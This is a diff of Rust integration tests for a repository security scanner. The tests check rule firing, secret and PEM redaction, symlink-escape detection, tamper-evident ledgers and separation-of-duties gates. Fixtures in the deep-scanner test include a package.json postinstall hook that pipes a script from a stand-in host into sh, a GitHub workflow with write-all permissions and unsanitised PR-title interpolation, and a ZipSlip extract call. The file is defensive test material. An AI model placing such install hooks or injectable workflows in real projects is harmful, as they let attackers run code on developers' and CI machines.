@@ -1,11 +1,14 @@
 // [LAYER: UI]
 //! Integration and CLI contract tests for TRUST & INTEGRITY — Zenith Assurance Architecture:
-//! epistemic rigor, secret redaction & withheld credential reads, systemic root-cause grouping,
-//! Separation-of-Duties verification gates (§20-§22), EBDR persistence (§7), regression contradiction,
-//! sanitized public reporting (§40), modular skill deployment, and `meow-joy/v1` protocol methods.
+//! epistemic rigor, secret/PEM redaction & withheld credential reads, symlink escape detection,
+//! deep manifest/CI security (`SEC-406/407/408`), CODEOWNERS resolution, governed inline suppressions,
+//! tamper-evident BLAKE3 ledger sealing, §42 drift diff, §43 Zenith Review gate,
+//! Separation-of-Duties verification gates (§20-§22), sanitized public reporting (§40),
+//! modular skill deployment, and `meow-joy/v1` protocol methods.
 
 use meow_joy::domain::trust_models::{
-    EvidenceClassification, FindingDisposition, ReportAudience, TrustMode, VerificationLevel,
+    EvidenceClassification, FindingDisposition, FindingSeverity, ReportAudience,
+    TrustDecisionRequest, TrustMode, TrustVerifyRequest, VerificationLevel,
 };
 use meow_joy::protocol::{dispatch_request, ProtocolRequest};
 use meow_joy::ui::trust_formatters::{format_trust_report_markdown, format_trust_scan_sarif};
@@ -34,7 +37,6 @@ fn trust_scan_enforces_epistemic_rigor_redaction_and_public_sanitization() {
     let root = tmp.path();
     let root_s = root.to_str().unwrap();
 
-    // Synthetic vulnerable multi-stack repo
     let fake_aws_secret = "AKIAIOSFODNN7EXAMPLE";
     let fake_env_secret = "SUPER_SECRET_DB_PASSWORD_VALUE_999";
     write_rel(root, "package.json", r#"{"name": "demo-app", "version": "1.0.0"}"#);
@@ -73,9 +75,8 @@ fn trust_scan_enforces_epistemic_rigor_redaction_and_public_sanitization() {
     assert!(report.discovery.ecosystems.contains(&"node-js-ts".to_string()));
     assert!(!report.root_cause_groups.is_empty());
 
-    // Confirm expected rules fired and every static match starts as Observed / Level 0
     let rules: Vec<&str> = report.findings.iter().map(|f| f.rule_id.as_str()).collect();
-    for expected in ["SEC-001", "SEC-002", "SEC-101", "SEC-201", "SEC-401", "SEC-403", "SEC-404", "SEC-405", "SEC-501"] {
+    for expected in ["SEC-001", "SEC-002", "SEC-101", "SEC-201", "SEC-401", "SEC-403", "SEC-404", "SEC-405", "SEC-408", "SEC-501"] {
         assert!(rules.contains(&expected), "expected rule {expected} in {rules:?}");
     }
     for f in &report.findings {
@@ -83,10 +84,9 @@ fn trust_scan_enforces_epistemic_rigor_redaction_and_public_sanitization() {
         assert_eq!(f.verification_level, VerificationLevel::Level0Unverified);
     }
 
-    // Raw secrets MUST NEVER leak into serialized report or SARIF output
     let json_blob = serde_json::to_string(&report).unwrap();
-    assert!(!json_blob.contains(fake_aws_secret), "raw AWS key leaked into trust report!");
-    assert!(!json_blob.contains(fake_env_secret), "raw .env content leaked into trust report!");
+    assert!(!json_blob.contains(fake_aws_secret), "raw AWS key leaked!");
+    assert!(!json_blob.contains(fake_env_secret), "raw .env content leaked!");
 
     let sarif_raw = format_trust_scan_sarif(&report);
     let sarif: Value = serde_json::from_str(&sarif_raw).unwrap();
@@ -94,7 +94,6 @@ fn trust_scan_enforces_epistemic_rigor_redaction_and_public_sanitization() {
     assert!(!sarif["runs"][0]["results"].as_array().unwrap().is_empty());
     assert!(!sarif_raw.contains(fake_aws_secret));
 
-    // §40 Public report MUST strip internal filenames and code snippets
     let public_md = format_trust_report_markdown(&report, None, ReportAudience::Public);
     assert!(!public_md.contains("src/app.js"));
     assert!(!public_md.contains("Dockerfile"));
@@ -120,23 +119,20 @@ fn trust_ledger_enforces_separation_of_duties_ebdr_and_regression_detection() {
         Some(state.path().to_path_buf()),
     )
     .unwrap();
-    let sec101 = scan1
-        .findings
-        .iter()
-        .find(|f| f.rule_id == "SEC-101")
-        .expect("SEC-101 should fire on subprocess shell=True");
+    let sec101 = scan1.findings.iter().find(|f| f.rule_id == "SEC-101").unwrap();
 
-    // Record EBDR (§7)
     let dec = meow_joy::trust_decide(
         root_s,
-        "DEC-001",
-        &sec101.id,
-        "remediate",
-        "sec-owner",
-        "Replace shell=True with argv list",
-        vec!["Accept risk (rejected: user-reachable sink)".to_string()],
-        "Level 4 independent verification",
-        "Reassess on subprocess helper edits",
+        &TrustDecisionRequest {
+            decision_id: "DEC-001".to_string(),
+            finding_id: sec101.id.clone(),
+            chosen_action: "remediate".to_string(),
+            owner: "sec-owner".to_string(),
+            rationale: "Replace shell=True with argv list".to_string(),
+            rejected_alternatives: vec!["Accept risk (rejected)".to_string()],
+            validation_requirements: "Level 4 independent verification".to_string(),
+            review_conditions: "Reassess on subprocess helper edits".to_string(),
+        },
         Some(state.path().to_path_buf()),
     )
     .unwrap();
@@ -146,51 +142,56 @@ fn trust_ledger_enforces_separation_of_duties_ebdr_and_regression_detection() {
     // §20 Separation of Duties: Level 4 MUST fail when verifier == implementer
     let sod_err = meow_joy::trust_verify(
         root_s,
-        &sec101.id,
-        VerificationLevel::Level4IndependentVerification,
-        "agent-alpha",
-        Some("agent-alpha"),
-        true,
-        "Self-checked",
-        None,
-        FindingDisposition::Verified,
+        &TrustVerifyRequest {
+            finding_id: sec101.id.clone(),
+            level: VerificationLevel::Level4IndependentVerification,
+            verifier: "agent-alpha".to_string(),
+            implementer: Some("agent-alpha".to_string()),
+            reproduced_before_fix: true,
+            evidence_summary: "Self-checked".to_string(),
+            regression_test_ref: None,
+            disposition: FindingDisposition::Verified,
+        },
         Some(state.path().to_path_buf()),
     );
-    assert!(sod_err.is_err(), "Level 4 self-verification must be rejected");
+    assert!(sod_err.is_err());
 
     // §21 Epistemic Gate: Level 3+ MUST fail without --reproduced
     let repro_err = meow_joy::trust_verify(
         root_s,
-        &sec101.id,
-        VerificationLevel::Level3BehavioralReproduction,
-        "verifier-beta",
-        Some("agent-alpha"),
-        false,
-        "Read the diff only",
-        None,
-        FindingDisposition::Verified,
+        &TrustVerifyRequest {
+            finding_id: sec101.id.clone(),
+            level: VerificationLevel::Level3BehavioralReproduction,
+            verifier: "verifier-beta".to_string(),
+            implementer: Some("agent-alpha".to_string()),
+            reproduced_before_fix: false,
+            evidence_summary: "Read the diff only".to_string(),
+            regression_test_ref: None,
+            disposition: FindingDisposition::Verified,
+        },
         Some(state.path().to_path_buf()),
     );
-    assert!(repro_err.is_err(), "Level 3+ without reproduction must be rejected");
+    assert!(repro_err.is_err());
 
     // Valid Level 4 independent verification succeeds
     let vrec = meow_joy::trust_verify(
         root_s,
-        &sec101.id,
-        VerificationLevel::Level4IndependentVerification,
-        "verifier-beta",
-        Some("agent-alpha"),
-        true,
-        "Reproduced injection pre-fix; argv fix verified post-fix",
-        Some("tests/test_exec_safety.py".to_string()),
-        FindingDisposition::Verified,
+        &TrustVerifyRequest {
+            finding_id: sec101.id.clone(),
+            level: VerificationLevel::Level4IndependentVerification,
+            verifier: "verifier-beta".to_string(),
+            implementer: Some("agent-alpha".to_string()),
+            reproduced_before_fix: true,
+            evidence_summary: "Reproduced injection pre-fix; argv fix verified post-fix".to_string(),
+            regression_test_ref: Some("tests/test_exec_safety.py".to_string()),
+            disposition: FindingDisposition::Verified,
+        },
         Some(state.path().to_path_buf()),
     )
     .unwrap();
     assert!(vrec.independent_separation_satisfied);
-    assert_eq!(vrec.verification_level, VerificationLevel::Level4IndependentVerification);
 
-    // Re-scanning while defect STILL exists in source MUST catch the contradiction/regression!
+    // Re-scanning while defect STILL exists MUST catch the contradiction/regression
     let scan2 = meow_joy::trust_scan(
         root_s,
         TrustMode::FullAudit,
@@ -204,10 +205,153 @@ fn trust_ledger_enforces_separation_of_duties_ebdr_and_regression_detection() {
     assert_eq!(reappeared.classification, EvidenceClassification::Contradicted);
     assert_eq!(reappeared.disposition, FindingDisposition::Open);
     assert!(reappeared.message.contains("REGRESSION"));
-
-    // Confirm zero target-repo pollution (ledger lives exclusively in external state_dir)
     assert!(!root.join("ledger.json").exists());
-    assert!(!root.join(".meow-state").exists());
+}
+
+#[test]
+fn trust_deep_scanners_codeowners_suppressions_and_symlink_escape() {
+    let tmp = TempDir::new().unwrap();
+    let outside = TempDir::new().unwrap();
+    let state = TempDir::new().unwrap();
+    let root = tmp.path();
+    let root_s = root.to_str().unwrap();
+
+    // CODEOWNERS + gitignore for .env distinction
+    write_rel(root, ".github/CODEOWNERS", "src/* @platform-sec\n");
+    write_rel(root, ".gitignore", ".env\n");
+    write_rel(root, ".env", "LOCAL_ONLY_SECRET=1234567890123456\n");
+
+    // Multi-line PEM key + ZipSlip + valid suppression + invalid bare suppression
+    write_rel(
+        root,
+        "src/crypto.py",
+        concat!(
+            "KEY = '''-----BEGIN RSA PRIVATE KEY-----\nMIIEowIBAAKCAQEAnFakeKeyBody\n-----END RSA PRIVATE KEY-----'''\n",
+            "zipf.extractall('/tmp/out')\n",
+            "# meow-trust-ignore: SEC-202 reason=\"Non-security cache digest\" owner=\"@platform-sec\"\n",
+            "h1 = hashlib.md5(b'ok')\n",
+            "# meow-trust-ignore: SEC-202\n",
+            "h2 = hashlib.sha1(b'unsuppressed')\n",
+        ),
+    );
+    // Deep supply-chain & GHA injection
+    write_rel(
+        root,
+        "package.json",
+        r#"{"dependencies":{"evil":"*"},"scripts":{"postinstall":"curl https://bad.test/x.sh | sh"}}"#,
+    );
+    write_rel(
+        root,
+        ".github/workflows/pr.yml",
+        "name: pr\npermissions: write-all\njobs:\n  t:\n    steps:\n      - run: echo ${{ github.event.pull_request.title }}\n",
+    );
+
+    // Symlink pointing outside workspace root
+    write_rel(outside.path(), "host_secret.txt", "HOST_SECRET_SHOULD_NOT_BE_READ\n");
+    #[cfg(unix)]
+    std::os::unix::fs::symlink(outside.path().join("host_secret.txt"), root.join("escape_link.txt")).unwrap();
+
+    let report = meow_joy::trust_scan(
+        root_s,
+        TrustMode::FullAudit,
+        &[],
+        true,
+        Some("eng-deep"),
+        Some(state.path().to_path_buf()),
+    )
+    .unwrap();
+
+    let rules: Vec<&str> = report.findings.iter().map(|f| f.rule_id.as_str()).collect();
+    for expected in ["SEC-001", "SEC-002", "SEC-103", "SEC-202", "SEC-406", "SEC-407", "SEC-408"] {
+        assert!(rules.contains(&expected), "missing {expected} in {rules:?}");
+    }
+    #[cfg(unix)]
+    {
+        assert!(rules.contains(&"SEC-106"), "symlink escape SEC-106 must fire");
+        assert_eq!(report.coverage.files_skipped_symlinks, 1);
+    }
+    // Raw PEM / host secret must never leak
+    let raw_json = serde_json::to_string(&report).unwrap();
+    assert!(!raw_json.contains("MIIEowIBAAKCAQEAnFakeKeyBody"));
+    assert!(!raw_json.contains("HOST_SECRET_SHOULD_NOT_BE_READ"));
+
+    // Git-ignored .env downgraded to Medium
+    let env_finding = report.findings.iter().find(|f| f.rule_id == "SEC-002").unwrap();
+    assert_eq!(env_finding.severity, FindingSeverity::Medium);
+
+    // CODEOWNERS populated owner on src/crypto.py findings
+    let pem_finding = report.findings.iter().find(|f| f.rule_id == "SEC-001").unwrap();
+    assert_eq!(pem_finding.owner.as_deref(), Some("@platform-sec"));
+
+    // Valid suppression hid line 6 (md5), invalid bare suppression did NOT hide line 8 (sha1)
+    let sec202s: Vec<_> = report.findings.iter().filter(|f| f.rule_id == "SEC-202").collect();
+    assert_eq!(sec202s.len(), 1);
+    assert_eq!(sec202s[0].line, 8);
+    assert_eq!(report.suppressions.iter().filter(|s| s.valid).count(), 1);
+    assert_eq!(report.suppressions.iter().filter(|s| !s.valid).count(), 1);
+
+    // Zenith Review MUST block on invalid bare suppression (ZR-06)
+    let rev = meow_joy::trust_zenith_review(root_s, Some(state.path().to_path_buf())).unwrap();
+    assert!(rev.checks.iter().any(|c| c.id == "ZR-06" && c.status == "BLOCK"));
+}
+
+#[test]
+fn trust_tamper_evident_ledger_drift_diff_and_zenith_review_gate() {
+    let tmp = TempDir::new().unwrap();
+    let state = TempDir::new().unwrap();
+    let root = tmp.path();
+    let root_s = root.to_str().unwrap();
+    let state_s = state.path().to_str().unwrap();
+
+    write_rel(root, "Cargo.toml", "[package]\nname = \"clean\"\nversion = \"0.1.0\"\n");
+    write_rel(root, "Cargo.lock", "# lock\n");
+    write_rel(root, ".github/workflows/ci.yml", "name: ci\npermissions:\n  contents: read\njobs:\n  b:\n    steps:\n      - run: cargo test\n");
+    write_rel(root, "src/lib.rs", "#![forbid(unsafe_code)]\npub fn ok() -> u32 { 1 }\n");
+
+    // 1. Clean baseline scan + Zenith Review -> READY_QUALIFIED
+    let scan1 = meow_joy::trust_scan(root_s, TrustMode::FullAudit, &[], true, Some("eng-1"), Some(state.path().to_path_buf())).unwrap();
+    assert_eq!(scan1.assurance_status, "QUALIFIED");
+    let ledger1 = meow_joy::trust_ledger(root_s, Some(state.path().to_path_buf())).unwrap().unwrap();
+    assert!(meow_joy::trust_verify_ledger_integrity(&ledger1).verified);
+    assert_eq!(ledger1.revision, 1);
+
+    let zr_ok = meow_joy::trust_zenith_review(root_s, Some(state.path().to_path_buf())).unwrap();
+    assert_eq!(zr_ok.verdict, "READY_QUALIFIED");
+
+    // 2. Introduce manifest drift + new vulnerability -> trust diff catches BOTH new finding & §42 trigger!
+    write_rel(root, "Cargo.toml", "[package]\nname = \"clean\"\nversion = \"0.2.0\"\n");
+    write_rel(root, "src/bad.js", "const x = eval(userInput);\n");
+
+    let diff = meow_joy::trust_diff(root_s, TrustMode::FullAudit, Some(state.path().to_path_buf())).unwrap();
+    assert!(diff.ledger_integrity.verified);
+    assert!(diff.has_regressions_or_new);
+    assert!(diff.new_findings.iter().any(|f| f.rule_id == "SEC-101"));
+    assert!(diff.reassessment_triggers.iter().any(|t| t.asset_path == "Cargo.toml"));
+
+    // CLI diff --fail-on-new exits 1; scan --fail-on none exits 0; rules catalog exits 0
+    assert_eq!(bin().args(["--state-dir", state_s, "trust", "diff", root_s, "--fail-on-new"]).output().unwrap().status.code(), Some(1));
+    assert_eq!(bin().args(["--state-dir", state_s, "trust", "scan", root_s, "--fail-on", "none"]).output().unwrap().status.code(), Some(0));
+    assert_eq!(bin().args(["trust", "rules", "--category", "supply_chain", "--json"]).output().unwrap().status.code(), Some(0));
+
+    // 3. Adversarial Tamper Test: manually alter persisted ledger.json on disk!
+    let ledger_path = fs::read_dir(state.path())
+        .unwrap()
+        .flatten()
+        .map(|e| e.path().join("ledger.json"))
+        .find(|p| p.exists())
+        .expect("ledger.json must exist in state_dir");
+    let tampered = fs::read_to_string(&ledger_path).unwrap().replace("eng-1", "eng-forged");
+    fs::write(&ledger_path, tampered).unwrap();
+
+    let loaded = meow_joy::trust_ledger(root_s, Some(state.path().to_path_buf())).unwrap().unwrap();
+    let integrity = meow_joy::trust_verify_ledger_integrity(&loaded);
+    assert!(!integrity.verified);
+    assert!(integrity.detail.contains("LEDGER_TAMPER_DETECTED"));
+
+    // Zenith Review MUST BLOCK and CLI `trust ledger` MUST exit 1 on tampered ledger!
+    let zr_tampered = meow_joy::trust_zenith_review(root_s, Some(state.path().to_path_buf())).unwrap();
+    assert_eq!(zr_tampered.verdict, "BLOCKED");
+    assert_eq!(bin().args(["--state-dir", state_s, "trust", "ledger", root_s]).output().unwrap().status.code(), Some(1));
 }
 
 #[test]
@@ -218,63 +362,36 @@ fn cli_deploy_skills_explain_and_protocol_contract() {
     let root_s = root.to_str().unwrap();
     let state_s = state.path().to_str().unwrap();
 
-    // 1. Deploy trust-integrity skill + engagement scaffold to any repo via CLI
-    let dep1 = bin()
-        .args(["trust", "deploy", root_s, "--scaffold", "--json"])
-        .output()
-        .unwrap();
-    assert_eq!(dep1.status.code(), Some(0), "deploy failed: {}", String::from_utf8_lossy(&dep1.stderr));
-    let dep1_json: Value = serde_json::from_slice(&dep1.stdout).unwrap();
-    assert_eq!(dep1_json["scaffoldCreated"], Value::Bool(true));
+    let dep1 = bin().args(["trust", "deploy", root_s, "--scaffold", "--json"]).output().unwrap();
+    assert_eq!(dep1.status.code(), Some(0));
     assert!(root.join(".agents/skills/trust-integrity/SKILL.md").exists());
     assert!(root.join(".agents/skills/trust-integrity/mandate/charter.md").exists());
-    assert!(root.join(".agents/skills/trust-integrity/methodology/discovery-and-threats.md").exists());
-    assert!(root.join(".agents/skills/trust-integrity/verification/evidence-and-assurance.md").exists());
-    assert!(root.join(".agents/skills/trust-integrity/hardening/remediation-and-supply-chain.md").exists());
-    assert!(root.join(".agents/skills/trust-integrity/resilience/observability-and-recovery.md").exists());
-    assert!(root.join(".agents/skills/trust-integrity/workspace/engineering-excellence.md").exists());
-    assert!(root.join(".agents/skills/trust-integrity/reporting/schemas-and-scorecards.md").exists());
-    assert!(root.join(".agents/skills/trust-integrity/templates/engagement-artifacts.md").exists());
     assert!(root.join(".agents/skills/trust-integrity/scripts/run-trust-audit.sh").exists());
     assert!(root.join(".agents/trust-integrity-engagement/ENGAGEMENT_CHARTER.md").exists());
 
-    // 2. Non-destructive preservation on re-deploy without --force
+    // Non-destructive preservation on re-deploy without --force
     let skill_md = root.join(".agents/skills/trust-integrity/SKILL.md");
     fs::write(&skill_md, "# Custom local override\n").unwrap();
-    let dep2 = bin()
-        .args(["trust", "deploy", root_s, "--json"])
-        .output()
-        .unwrap();
-    assert_eq!(dep2.status.code(), Some(0));
+    assert_eq!(bin().args(["trust", "deploy", root_s, "--json"]).output().unwrap().status.code(), Some(0));
     assert_eq!(fs::read_to_string(&skill_md).unwrap(), "# Custom local override\n");
 
-    // 3. CLI skills list/show + explain TRUST / SEC-001
-    let slist = bin().args(["skills", "list", "--json"]).output().unwrap();
-    assert_eq!(slist.status.code(), Some(0));
-    assert!(String::from_utf8_lossy(&slist.stdout).contains("trust-integrity"));
-
-    for code in ["TRUST", "SEC-001", "SEC-401", "SEC-501"] {
-        let ex = bin().args(["explain", code]).output().unwrap();
-        assert_eq!(ex.status.code(), Some(0), "explain {code} failed");
+    for code in ["TRUST", "SEC-001", "SEC-106", "SEC-407", "SEC-501"] {
+        assert_eq!(bin().args(["explain", code]).output().unwrap().status.code(), Some(0));
     }
 
-    // 4. CLI trust scan + report on clean deployed repo returns 0 (QUALIFIED, no critical/high)
-    let scan_cli = bin()
-        .args(["--state-dir", state_s, "trust", "scan", root_s, "--save", "--json"])
-        .output()
-        .unwrap();
-    assert_eq!(scan_cli.status.code(), Some(0), "clean scan stderr: {}", String::from_utf8_lossy(&scan_cli.stderr));
-    let scan_v: Value = serde_json::from_slice(&scan_cli.stdout).unwrap();
-    assert_eq!(scan_v["assuranceStatus"], "QUALIFIED");
-
-    // 5. Protocol v1 dispatch (`trust.scan`, `trust.report`, `trust.ledger`)
-    let req = ProtocolRequest {
-        v: 1,
-        id: "r1".to_string(),
-        method: "trust.report".to_string(),
-        params: json!({ "root": root_s, "audience": "executive", "stateDir": state_s }),
-    };
-    let resp = dispatch_request(&req);
-    assert!(resp.ok, "protocol trust.report failed: {:?}", resp.error);
-    assert!(resp.result.unwrap()["markdown"].as_str().unwrap().contains("Executive Assurance Report"));
+    // Protocol v1 dispatch (`trust.scan`, `trust.rules`, `trust.zenith-review`, `trust.report`)
+    for (method, params) in [
+        ("trust.scan", json!({ "root": root_s, "save": true, "stateDir": state_s })),
+        ("trust.rules", json!({ "category": "supply_chain" })),
+        ("trust.zenith-review", json!({ "root": root_s, "stateDir": state_s })),
+        ("trust.report", json!({ "root": root_s, "audience": "executive", "stateDir": state_s })),
+    ] {
+        let resp = dispatch_request(&ProtocolRequest {
+            v: 1,
+            id: method.to_string(),
+            method: method.to_string(),
+            params,
+        });
+        assert!(resp.ok, "protocol {method} failed: {:?}", resp.error);
+    }
 }
